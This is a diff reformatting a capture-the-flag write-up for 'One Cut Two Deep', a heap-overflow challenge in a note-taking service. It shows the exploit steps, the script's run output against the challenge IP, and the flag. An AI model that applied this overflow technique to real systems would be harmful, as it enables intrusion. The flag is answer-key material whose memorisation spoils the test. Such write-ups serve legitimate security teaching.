@@ -1,21 +1,34 @@
-Challenge Information
-Name: One Cut Two Deep
-Category: Binary Exploitation / Memory Corruption
-Difficulty: Medium
+# Challenge: One Cut Two Deep
 
-Description:
+| Field | Value |
+|-------|-------|
+| **Name** | One Cut Two Deep |
+| **Category** | Binary Exploitation / Memory Corruption |
+| **Difficulty** | Medium |
 
-Within the dojo, records are kept with care. Each scroll is written, stored, and revisited in time.
-Yet even in disciplined systems, imperfections exist.
-Observe closely. What is written is not always what is remembered.
+---
 
-Connection: nc 212.2.254.96 7005
+## Description
 
-Initial Reconnaissance
-Step 1: Connecting to the Service
+> Within the dojo, records are kept with care. Each scroll is written, stored, and revisited in time.
+> Yet even in disciplined systems, imperfections exist.
+> Observe closely. What is written is not always what is remembered.
+
+**Connection:** `nc 212.2.254.96 7005`
+
+---
+
+## Initial Reconnaissance
+
+### Step 1: Connecting to the Service
+
+```bash
 nc 212.2.254.96 7005
-Output:
+```
 
+**Output:**
+
+```
 Dojo Scrolls
 - a simple note taking app for warriors
 1) Create note
@@ -23,51 +36,66 @@ Dojo Scrolls
 3) Show note
 4) Exit
 >
+```
+
 The application is a simple note-taking system with three operations:
 
-Create note - Store a new note
-Edit note - Modify an existing note
-Show note - Display a note's content
-Understanding the Application
-Step 2: Testing Basic Functionality
+- **Create note** - Store a new note
+- **Edit note** - Modify an existing note
+- **Show note** - Display a note's content
+
+## Understanding the Application
+
+### Step 2: Testing Basic Functionality
+
 We need to understand how each function works:
 
-Create Note:
+**Create Note:**
+- Asks for index (0-2)
+- Asks for size
+- Asks for data
 
-Asks for index (0-2)
-Asks for size
-Asks for data
-Show Note:
+**Show Note:**
+- Asks for index
+- Displays the note content
 
-Asks for index
-Displays the note content
-Edit Note:
+**Edit Note:**
+- Asks for index
+- Asks for new size
+- Asks for new data
 
-Asks for index
-Asks for new size
-Asks for new data
-Vulnerability Analysis
-Key Observation: The Edit Function
+## Vulnerability Analysis
+
+### ### Key Observation: The Edit Function
+
 The hint "What is written is not always what is remembered" suggests a memory inconsistency. The critical clue is that the Edit function asks for a new size.
 
-The Vulnerability: Heap Corruption via Size Mismatch
+### The Vulnerability: Heap Corruption via Size Mismatch
+
 When you edit a note with a larger size than originally allocated:
 
-The old buffer is too small for the new data
-Writing beyond the buffer corrupts adjacent heap memory
-This overwrites the next note's metadata/data
-This is a classic heap buffer overflow vulnerability!
+1. The old buffer is too small for the new data
+2. Writing beyond the buffer corrupts adjacent heap memory
+3. This overwrites the next note's metadata/data
 
-Exploitation Strategy
-Step 3: The Attack Plan
-Create two notes (index 0 and 1)
-Edit note 0 with a much larger size
-The overflow corrupts note 1's memory
-Showing note 1 reveals the corruption and potentially hidden data
-The Exploit
-Step 4: Creating the Exploit Script
+This is a classic **heap buffer overflow** vulnerability!
+
+## Exploitation Strategy
+
+### Step 3: The Attack Plan
+
+1. Create two notes (index 0 and 1)
+2. Edit note 0 with a much larger size
+3. The overflow corrupts note 1's memory
+4. Showing note 1 reveals the corruption and potentially hidden data
+
+## The Exploit
+
+### Step 4: Creating the Exploit Script
+
 Here's the complete Python exploit:
 
+```python
 import socket
 import time
 
@@ -188,12 +216,19 @@ def interact(host, port):
 
 if __name__ == "__main__":
     interact("212.2.254.96", 7005)
-Running the Exploit
-Step 5: Execute the Script
-Command:
+```
 
+## Running the Exploit
+
+### Step 5: Execute the Script
+
+**Command:**
+```bash
 python3 exploit.py
-Output:
+```
+
+**Output:**
+```
 
 ============================================================
 STEP 1: Create note 0 with size 10
@@ -286,54 +321,83 @@ Note[0]: YYYYYYYYYYYYYYYYYYYY
 Index: 
 ⚠️ Note is corrupted!
 ctf7{heap_c0rrupti0n_break5_bush1d0}
-Flag
-ctf7{heap_c0rrupti0n_break5_bush1d0}
-Technical Deep Dive
-Why This Works
-1. Memory Layout
+```
+
+## Flag
+
+`ctf7{heap_c0rrupti0n_break5_bush1d0}`
+
+---
+
+## Technical Deep Dive
+
+### Why This Works
+
+#### 1. Memory Layout
+
 When notes are created, they're stored sequentially in heap memory:
 
+```
 Heap Memory:
 [Note 0: 10 bytes] [Note 1: 10 bytes] [Other data...]
-2. The Vulnerability
+```
+
+#### 2. The Vulnerability
+
 When editing note 0 with a larger size (20 bytes instead of 10):
 
+```
 Before Edit:
 [AAAAAAAAAA] [BBBBBBBBBB] [Hidden Flag Data...]
    Note 0       Note 1      Note 2 (hidden)
 
 After Edit (size 20):
 [YYYYYYYYYYYYYYYYYYYY...] [Corrupted] [Flag Revealed!]
-   Note 0 (overflows)        Note 1     
+   Note 0 (overflows)        Note 1
+```
+
 The 20 Y's overflow note 0's original 10-byte buffer, corrupting note 1's metadata.
 
-3. Corruption Detection
+#### 3. Corruption Detection
+
 The application detects the corruption and prints:
 
+```
 ⚠️ Note is corrupted!
+```
+
 Then it reveals the flag that was stored in hidden memory!
 
- 
-Commands Summary
+---
+
+## Commands Summary
+
+```bash
 # Connect manually
 nc 212.2.254.96 7005
 
 # Run automated exploit
 python3 exploit.py
-Exploitation Steps:
+```
 
-Create note 0 (size 10)
-Create note 1 (size 10)
-Edit note 0 with larger size (20)
-Show note 1 → Flag revealed!
-Conclusion
+**Exploitation Steps:**
+
+1. Create note 0 (size 10)
+2. Create note 1 (size 10)
+3. Edit note 0 with larger size (20)
+4. Show note 1 → Flag revealed!
+
+---
+
+## Conclusion
+
 This challenge demonstrates a critical vulnerability in memory management: improper size validation during buffer editing. The exploit leverages heap overflow to corrupt adjacent memory and reveal hidden flag data.
 
-Flag: ctf7{heap_c0rrupti0n_break5_bush1d0}
+**Flag:** `ctf7{heap_c0rrupti0n_break5_bush1d0}`
 
 The challenge teaches important lessons about:
 
-Heap memory corruption
-Buffer overflow vulnerabilities
-Importance of proper bounds checking
-Memory reallocation best practices
+- Heap memory corruption
+- Buffer overflow vulnerabilities
+- Importance of proper bounds checking
+- Memory reallocation best practices
